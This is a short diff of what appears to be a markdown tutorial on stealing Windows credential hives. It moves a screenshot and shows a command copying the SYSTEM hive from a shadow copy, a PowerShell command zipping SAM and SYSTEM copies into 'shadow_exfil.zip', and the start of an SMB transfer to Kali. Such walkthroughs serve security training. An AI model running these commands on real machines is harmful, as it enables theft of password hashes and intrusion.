@@ -301,17 +301,14 @@ copy "\\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy1\Windows\System32\config\SY
 Output:<br>
 <img width="750" height="197" alt="image" src="https://github.com/user-attachments/assets/18f3dbf5-407a-48ca-a42e-a0a98c8cc092" />
 
-
-Files in temp:<br>
-<img width="217" height="182" alt="image" src="https://github.com/user-attachments/assets/1ded181c-ed4e-4808-a643-84ab88dfd34d" />
-
-
 ### Compress
 ```
 powershell -Command "Compress-Archive -Path C:\temp\SAM_shadow,C:\temp\SYSTEM_shadow -DestinationPath C:\temp\shadow_exfil.zip -Force"
 ```
 <img width="738" height="77" alt="image" src="https://github.com/user-attachments/assets/6cc67b75-ee6d-4132-8ec8-3eb8a1479ea3" />
 
+Files in temp:<br>
+<img width="217" height="182" alt="image" src="https://github.com/user-attachments/assets/1ded181c-ed4e-4808-a643-84ab88dfd34d" />
 
 ### Transfer via SMB:
 On Kali:
